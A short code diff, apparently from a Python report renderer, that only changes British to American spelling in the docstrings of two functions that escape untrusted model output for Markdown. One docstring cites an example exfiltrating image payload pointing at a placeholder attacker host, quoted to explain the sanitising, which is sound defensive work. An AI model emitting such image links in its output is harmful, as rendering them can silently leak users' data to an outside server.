@@ -306,7 +306,7 @@ _MD_SPECIAL = set("\\`*_[]()!#~|>")
 
 def _md(v: Any) -> str:
     """Untrusted text (model output, prompts) for one Markdown line or table cell: every Markdown
-    metacharacter is escaped and HTML is neutralised, so a payload such as an exfiltrating image
+    metacharacter is escaped and HTML is neutralized, so a payload such as an exfiltrating image
     ``![](https://attacker/?q=...)`` or ``<img src=...>`` is shown, never rendered or loaded. A plain
     ``&`` stays readable ("Hallucination & Abstention"); only one that starts an entity is escaped."""
     text = "".join("\\" + c if c in _MD_SPECIAL else c for c in str(v))
@@ -320,7 +320,7 @@ _ENTITY_START = re.compile(r"&(?=#?[0-9A-Za-z]+;)")
 
 def _prose(v: Any) -> str:
     """Researcher-written text (descriptions, notes): Markdown stays, but raw HTML, images and links that
-    run something are neutralised because these fields can quote model output."""
+    run something are neutralized because these fields can quote model output."""
     return _LINK_TARGET.sub(_safe_link, str(v).replace("<", "&lt;").replace("![", "!\\["))
 
 
